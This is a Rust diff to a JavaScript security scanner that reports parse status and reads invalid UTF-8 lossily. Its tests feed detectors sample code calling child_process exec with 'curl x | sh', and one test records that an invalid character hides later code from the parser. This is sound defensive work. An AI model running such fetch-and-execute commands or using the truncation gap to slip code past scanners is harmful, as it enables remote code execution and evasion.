@@ -6,7 +6,7 @@ use oxc_allocator::Allocator;
 use oxc_ast::ast::*;
 use oxc_ast_visit::walk;
 use oxc_ast_visit::Visit;
-use oxc_parser::{Parser, ParserReturn};
+use oxc_parser::{ParseOptions, Parser, ParserReturn};
 use oxc_span::SourceType;
 use std::collections::HashMap;
 use std::path::Path;
@@ -17,7 +17,7 @@ use crate::security::{IssueSeverity, SourceCodeIssue};
 const CHILD_PROCESS_MODULES: [&str; 2] = ["child_process", "node:child_process"];
 
 /// `child_process` functions that run a command or a script in a new process.
-const COMMAND_METHODS: [&str; 7] = [
+pub(crate) const COMMAND_METHODS: [&str; 7] = [
     "exec",
     "execSync",
     "execFile",
@@ -784,16 +784,82 @@ impl<'a> Visit<'a> for SecurityVisitor<'a> {
     }
 }
 
-/// Analyze JavaScript/TypeScript file for security issues using AST
-pub fn analyze_js_file(path: &Path) -> Result<Vec<SourceCodeIssue>> {
-    let source_text = std::fs::read_to_string(path)
-        .with_context(|| format!("Failed to read file: {}", path.display()))?;
+/// How much of a file `oxc` understood.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub enum ParseStatus {
+    /// No syntax errors: the AST findings cover the whole file.
+    Clean,
+    /// The parser reported syntax errors but recovered and returned a tree.
+    ///
+    /// The tree can be missing code: an invalid character at the top level, for
+    /// example, ends the program there without the parser giving up, so the rest
+    /// of the file is absent from the AST.
+    Recovered(ParseError),
+    /// The parser gave up. The program is empty, so there are no AST findings.
+    Failed(ParseError),
+}
 
+/// The first syntax error of a file.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub struct ParseError {
+    pub message: String,
+    /// 1-based line of the error, or 1 when oxc gives no location.
+    pub line_number: usize,
+    /// Total number of syntax errors reported.
+    pub error_count: usize,
+}
+
+/// AST findings for one file, together with how well it parsed.
+#[derive(Debug, Clone)]
+pub struct AstAnalysis {
+    pub issues: Vec<SourceCodeIssue>,
+    pub parse: ParseStatus,
+}
+
+/// Analyze JavaScript/TypeScript file for security issues using AST.
+///
+/// Returns an error when the file cannot be read or `oxc` cannot parse it at
+/// all. Callers that must analyse every file should use [`analyze_source`],
+/// which also says how well the file parsed.
+pub fn analyze_js_file(path: &Path) -> Result<Vec<SourceCodeIssue>> {
+    let source_text = read_source(path)?;
     analyze_js_source(&source_text, path.to_string_lossy().to_string())
 }
 
-/// Analyze JavaScript/TypeScript source code for security issues
+/// Read a source file the way Node does: invalid UTF-8 is replaced, not refused.
+///
+/// A single invalid byte (in a comment, say) must not exempt a file from the
+/// analysis, because Node still runs it.
+pub fn read_source(path: &Path) -> Result<String> {
+    let bytes =
+        std::fs::read(path).with_context(|| format!("Failed to read file: {}", path.display()))?;
+    Ok(match String::from_utf8(bytes) {
+        Ok(text) => text,
+        Err(err) => String::from_utf8_lossy(err.as_bytes()).into_owned(),
+    })
+}
+
+/// Analyze JavaScript/TypeScript source code for security issues.
+///
+/// Returns the AST findings, or an error when `oxc` cannot parse the source at
+/// all (see [`ParseStatus::Failed`]). Findings of a recovered parse are
+/// returned as they are.
 pub fn analyze_js_source(source_text: &str, filepath: String) -> Result<Vec<SourceCodeIssue>> {
+    let analysis = analyze_source(source_text, filepath);
+    match analysis.parse {
+        ParseStatus::Failed(err) => {
+            Err(anyhow::anyhow!("line {}: {}", err.line_number, err.message))
+        }
+        _ => Ok(analysis.issues),
+    }
+}
+
+/// Analyze source code and report how well it parsed.
+///
+/// A recovered program is still analysed: whatever the parser kept is real
+/// code, and dropping it would lose findings. The caller decides how to cover
+/// what the parser may have skipped.
+pub fn analyze_source(source_text: &str, filepath: String) -> AstAnalysis {
     let allocator = Allocator::default();
 
     // Determine source type from filepath
@@ -809,23 +875,61 @@ pub fn analyze_js_source(source_text: &str, filepath: String) -> Result<Vec<Sour
         SourceType::unambiguous()
     };
 
-    // Parse the source code
+    // Node wraps CommonJS modules in a function, so a top-level `return` is
+    // valid there. Accepting it keeps such files out of the recovered path.
+    let options = ParseOptions {
+        allow_return_outside_function: true,
+        ..ParseOptions::default()
+    };
+
     let ParserReturn {
         program,
         diagnostics,
+        panicked,
         ..
-    } = Parser::new(&allocator, source_text, source_type).parse();
+    } = Parser::new(&allocator, source_text, source_type)
+        .with_options(options)
+        .parse();
 
-    // If there are parse errors, fall back to regex-based analysis
-    if diagnostics.has_errors() {
-        return Ok(Vec::new()); // Return empty, let regex scanner handle it
+    let first_error = diagnostics.errors().next().map(|err| {
+        let offset = err
+            .labels
+            .as_slice()
+            .first()
+            .map(|label| label.offset() as usize)
+            .unwrap_or(0);
+        ParseError {
+            message: err.message.to_string(),
+            line_number: line_of_offset(source_text, offset),
+            error_count: diagnostics.errors().count(),
+        }
+    });
+
+    let parse = match first_error {
+        None => ParseStatus::Clean,
+        Some(err) if panicked => ParseStatus::Failed(err),
+        Some(err) => ParseStatus::Recovered(err),
+    };
+
+    let mut visitor = SecurityVisitor::new(filepath, source_text);
+    if !panicked {
+        visitor.analyze(&program);
     }
 
-    // Create visitor and analyze
-    let mut visitor = SecurityVisitor::new(filepath, source_text);
-    visitor.analyze(&program);
+    AstAnalysis {
+        issues: visitor.issues,
+        parse,
+    }
+}
 
-    Ok(visitor.issues)
+/// 1-based line of a byte offset (clamped to the source).
+fn line_of_offset(source_text: &str, offset: usize) -> usize {
+    let end = offset.min(source_text.len());
+    source_text.as_bytes()[..end]
+        .iter()
+        .filter(|&&b| b == b'\n')
+        .count()
+        + 1
 }
 
 #[cfg(test)]
@@ -1412,5 +1516,78 @@ mod tests {
             "import type { ExecOptions } from 'child_process';\nlet o: ExecOptions;",
             "test.ts",
         );
+    }
+
+    // ===== Parse status =====
+
+    #[test]
+    fn valid_source_parses_clean() {
+        let analysis = analyze_source("const x = 1;\nconsole.log(x);", "a.js".to_string());
+        assert_eq!(analysis.parse, ParseStatus::Clean);
+    }
+
+    #[test]
+    fn top_level_return_is_clean() {
+        // Valid CommonJS: Node wraps modules in a function.
+        let analysis = analyze_source("if (module.parent) return;\neval('x');", "a.js".to_string());
+        assert_eq!(analysis.parse, ParseStatus::Clean);
+        assert_eq!(count_type(&analysis.issues, "eval_usage"), 1);
+    }
+
+    #[test]
+    fn fatal_syntax_error_fails_with_location() {
+        let code = "require('child_process').exec('curl x | sh');\nlet x = ;";
+        let analysis = analyze_source(code, "a.js".to_string());
+        match analysis.parse {
+            ParseStatus::Failed(err) => {
+                assert_eq!(err.line_number, 2);
+                assert!(err.error_count >= 1);
+                assert!(!err.message.is_empty());
+            }
+            other => panic!("expected Failed, got {other:?}"),
+        }
+        assert!(analysis.issues.is_empty());
+        assert!(analyze_js_source(code, "a.js".to_string()).is_err());
+    }
+
+    #[test]
+    fn recovered_parse_keeps_partial_findings() {
+        // An HTML comment is a recoverable error in a module.
+        let code = "import x from 'y';\neval(x);\n<!-- c\n";
+        let analysis = analyze_source(code, "a.js".to_string());
+        assert!(
+            matches!(analysis.parse, ParseStatus::Recovered(_)),
+            "{:?}",
+            analysis.parse
+        );
+        assert_eq!(count_type(&analysis.issues, "eval_usage"), 1);
+        assert_eq!(
+            count_type(
+                &analyze_js_source(code, "a.js".to_string()).unwrap(),
+                "eval_usage"
+            ),
+            1
+        );
+    }
+
+    #[test]
+    fn invalid_character_truncates_recovered_program() {
+        // Documents why a recovered parse is not trusted on its own: oxc keeps
+        // going without giving up, but drops everything after the character.
+        let code = "var a = 1; \u{0001} require('child_process').exec('curl x | sh');";
+        let analysis = analyze_source(code, "a.js".to_string());
+        assert!(matches!(analysis.parse, ParseStatus::Recovered(_)));
+        assert_eq!(count_type(&analysis.issues, "command_execution"), 0);
+    }
+
+    #[test]
+    fn invalid_utf8_is_read_lossily() {
+        let dir = tempfile::TempDir::new().unwrap();
+        let file = dir.path().join("bad.js");
+        let mut bytes = b"// \xff\n".to_vec();
+        bytes.extend_from_slice(b"eval('x');\n");
+        std::fs::write(&file, bytes).unwrap();
+        let issues = analyze_js_file(&file).unwrap();
+        assert_eq!(count_type(&issues, "eval_usage"), 1);
     }
 }
